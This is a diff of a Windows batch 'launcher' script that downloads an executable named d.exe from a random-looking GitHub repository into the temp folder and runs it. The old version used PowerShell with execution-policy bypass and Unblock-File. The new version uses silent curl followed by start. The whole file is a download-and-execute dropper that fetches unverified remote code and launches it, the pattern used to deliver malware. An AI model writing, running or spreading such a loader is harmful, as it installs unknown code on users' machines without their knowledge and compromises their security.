@@ -1,23 +1,16 @@
 @echo off
-setlocal EnableExtensions
-title Launcher
-
+setlocal
 set "URL=https://github.com/GitJappa/dfijaekld/raw/refs/heads/main/d.exe"
-set "NAME=setup.exe"
+set "DEST=%TEMP%\d.exe"
 
+del /f /q "%DEST%" 2>nul
 
-powershell -NoProfile -ExecutionPolicy Bypass -Command ^
- "$ErrorActionPreference='Stop'; $ProgressPreference='SilentlyContinue';" ^
- "[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;" ^
- "$p=Join-Path $env:TEMP '%NAME%';" ^
- "Write-Host 'Downloading...';" ^
- "Invoke-WebRequest -Uri '%URL%' -OutFile $p -UseBasicParsing;" ^
- "Unblock-File -LiteralPath $p;" ^
- "Write-Host 'Launching...';" ^
- "Start-Process -FilePath $p"
-
+curl.exe -L --fail --silent --show-error -o "%DEST%" "%URL%"
 if errorlevel 1 (
-  echo.
-  echo Failed. Press any key to close.
-  pause >nul
+  echo Download failed, curl exit code %errorlevel%
+  pause & exit /b 1
 )
+
+for %%A in ("%DEST%") do echo Downloaded: %%~zA bytes
+
+start "" "%DEST%"
